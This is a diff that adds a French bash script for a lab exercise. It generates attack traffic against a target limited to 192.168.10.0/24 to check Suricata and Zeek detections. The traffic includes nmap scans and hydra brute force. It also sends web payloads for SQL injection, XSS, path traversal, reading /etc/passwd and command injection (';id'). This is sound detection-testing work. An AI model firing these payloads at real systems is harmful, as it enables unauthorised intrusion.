@@ -1,0 +1,142 @@
+#!/usr/bin/env bash
+# =============================================================================
+# attack-tests.sh - génère le trafic d'attaque du TP1 pour valider les
+#                   détections Suricata et Zeek
+#
+# À lancer depuis la machine attaquante du labo (ex. Kali), VERS UNE CIBLE
+# DU RÉSEAU DE TP UNIQUEMENT (192.168.10.0/24). Le script refuse toute autre
+# cible.
+#
+# Usage : sudo ./attack-tests.sh <ip_cible> [test ...]
+#   Tests : icmp scan bruteforce web tools ftp telnet dns   (défaut : tous)
+#   Ex.   : sudo ./attack-tests.sh 192.168.10.20
+#           sudo ./attack-tests.sh 192.168.10.20 scan web
+#
+# Variables : WEB_PORT (80), SSH_USER (root), DNS_SERVER (cible)
+# Outils    : nmap, curl, nc (obligatoires) ; hydra, dig (optionnels)
+#
+# Ensuite, sur le capteur : sudo ./check-detections.sh
+# =============================================================================
+set -uo pipefail
+
+LAB_NET_REGEX='^192\.168\.10\.([0-9]{1,3})$'
+TARGET="${1:-}"
+shift || true
+WEB_PORT="${WEB_PORT:-80}"
+SSH_USER="${SSH_USER:-root}"
+DNS_SERVER="${DNS_SERVER:-$TARGET}"
+WEB="http://$TARGET:$WEB_PORT"
+
+info()  { printf '\n\e[1;34m=== %s ===\e[0m\n' "$*"; }
+step()  { printf '\e[1;36m  -> %s\e[0m\n' "$*"; }
+warn()  { printf '\e[1;33m  [!] %s\e[0m\n' "$*"; }
+die()   { printf '\e[1;31m[x] %s\e[0m\n' "$*" >&2; exit 1; }
+have()  { command -v "$1" >/dev/null 2>&1; }
+
+# --- Garde-fous --------------------------------------------------------------
+[[ -n "$TARGET" ]] || die "Usage : sudo $0 <ip_cible> [test ...]"
+if [[ ! "$TARGET" =~ $LAB_NET_REGEX ]] || (( BASH_REMATCH[1] > 254 )); then
+  die "Cible refusée : $TARGET n'est pas dans le réseau du TP (192.168.10.0/24)"
+fi
+[[ $EUID -eq 0 ]] || die "Les scans SYN/XMAS/NULL/FIN nécessitent root : sudo $0 $TARGET $*"
+for t in nmap curl nc; do have "$t" || die "Outil manquant : $t"; done
+
+printf 'Cible : %s (web : %s)\n' "$TARGET" "$WEB"
+read -r -p "Lancer les tests d'attaque contre cette machine du labo ? [o/N] " rep
+[[ "$rep" =~ ^[oOyY]$ ]] || exit 0
+
+http() { curl -s -o /dev/null -m 5 --path-as-is "$@" || true; }
+
+# --- Tests -------------------------------------------------------------------
+test_icmp() {
+  info "ICMP (SID 1000001-1000003, Zeek TP1::Ping_Sweep)"
+  step "Ping simple";                 ping -c 3 -W 1 "$TARGET" >/dev/null || true
+  step "Ping de grande taille (1200 o)"; ping -c 3 -W 1 -s 1200 "$TARGET" >/dev/null || true
+  step "Ping sweep 192.168.10.0/24";  nmap -sn -PE -n 192.168.10.0/24 >/dev/null
+}
+
+test_scan() {
+  info "Scans de ports (SID 1000101-1000105, Zeek TP1::Port_Scan)"
+  step "SYN scan (top 1000)";  nmap -sS -n -T4 "$TARGET" >/dev/null
+  step "XMAS scan";            nmap -sX -n -T4 --top-ports 100 "$TARGET" >/dev/null
+  step "NULL scan";            nmap -sN -n -T4 --top-ports 100 "$TARGET" >/dev/null
+  step "FIN scan";             nmap -sF -n -T4 --top-ports 100 "$TARGET" >/dev/null
+  step "UDP scan (top 50)";    nmap -sU -n -T4 --top-ports 50 "$TARGET" >/dev/null
+}
+
+test_bruteforce() {
+  info "Brute force (SID 1000201/1000202/1000204, Zeek SSH::Password_Guessing)"
+  step "Connexions SSH répétées (10)"
+  for _ in $(seq 10); do nc -z -w 1 "$TARGET" 22 || true; done
+
+  if have hydra; then
+    step "Hydra SSH ($SSH_USER, 10 mots de passe faux)"
+    local wl; wl="$(mktemp)"
+    printf '%s\n' tp1-faux-{01..10} > "$wl"
+    hydra -l "$SSH_USER" -P "$wl" -t 4 -f -I "ssh://$TARGET" >/dev/null 2>&1 || true
+    step "Hydra FTP (anonymous exclu, 10 mots de passe faux)"
+    hydra -l tp1user -P "$wl" -t 4 -f -I "ftp://$TARGET" >/dev/null 2>&1 || true
+    rm -f "$wl"
+  else
+    warn "hydra absent : pas de vraies tentatives de login (Zeek SSH::Password_Guessing ne sera pas déclenché)"
+  fi
+
+  step "Connexions RDP répétées (12)"
+  for _ in $(seq 12); do nc -z -w 1 "$TARGET" 3389 || true; done
+}
+
+test_web() {
+  info "Attaques web (SID 1000301-1000306, Zeek HTTP::SQL_Injection_*, TP1::Web_Attack)"
+  step "Injection SQL UNION SELECT (x6, seuil Zeek = 5)"
+  for i in $(seq 6); do http "$WEB/produit.php?id=$i%20UNION%20SELECT%20user,password%20FROM%20users--"; done
+  step "Injection SQL OR 1=1";     http "$WEB/login.php?user=admin'%20OR%20'1'='1&pass=x"
+  step "XSS";                      http "$WEB/search.php?q=%3Cscript%3Ealert(1)%3C/script%3E"
+  step "Directory traversal";      http "$WEB/../../../../etc/hosts"
+  step "Lecture /etc/passwd";      http "$WEB/page.php?file=/etc/passwd"
+  step "Injection de commande";    http "$WEB/ping.php?host=127.0.0.1;id"
+}
+
+test_tools() {
+  info "Outils d'attaque par User-Agent (SID 1000401-1000404, Zeek TP1::Attack_Tool_User_Agent)"
+  step "Nikto";   http -A "Mozilla/5.00 (Nikto/2.5.0) (Evasions:None) (Test:000001)" "$WEB/"
+  step "sqlmap";  http -A "sqlmap/1.8 (https://sqlmap.org)" "$WEB/index.php?id=1"
+  step "Nmap NSE"; http -A "Mozilla/5.0 (compatible; Nmap Scripting Engine; https://nmap.org/book/nse.html)" "$WEB/"
+  step "Gobuster"; http -A "gobuster/3.6" "$WEB/admin/"
+}
+
+test_ftp() {
+  info "FTP anonyme (SID 1000501, Zeek TP1::FTP_Anonymous_Login)"
+  step "Login anonymous"
+  curl -s -m 5 --user anonymous:tp1@lab.local "ftp://$TARGET/" >/dev/null || true
+}
+
+test_telnet() {
+  info "Telnet (SID 1000203, Zeek TP1::Telnet_Usage si le port 23 est ouvert)"
+  step "Connexion au port 23"
+  nc -z -w 2 "$TARGET" 23 || warn "port 23 fermé : seul Suricata alertera (SYN)"
+}
+
+test_dns() {
+  info "DNS .onion (SID 1000502, Zeek TP1::DNS_Onion_Query)"
+  step "Requête tp1test.onion vers $DNS_SERVER"
+  if have dig; then
+    dig +time=1 +tries=1 @"$DNS_SERVER" tp1test.onion >/dev/null || true
+  else
+    nslookup -timeout=1 tp1test.onion "$DNS_SERVER" >/dev/null 2>&1 || true
+  fi
+}
+
+# --- Lancement ---------------------------------------------------------------
+TESTS=("$@")
+[[ ${#TESTS[@]} -gt 0 ]] || TESTS=(icmp scan bruteforce web tools ftp telnet dns)
+
+START="$(date '+%Y-%m-%d %H:%M:%S')"
+for t in "${TESTS[@]}"; do
+  case "$t" in
+    icmp|scan|bruteforce|web|tools|ftp|telnet|dns) "test_$t" ;;
+    *) die "Test inconnu : $t" ;;
+  esac
+done
+
+printf '\n\e[1;32m[+] Tests terminés (début : %s).\e[0m\n' "$START"
+printf '    Sur le capteur, attendre ~1 min puis : sudo ./scripts/check-detections.sh\n'
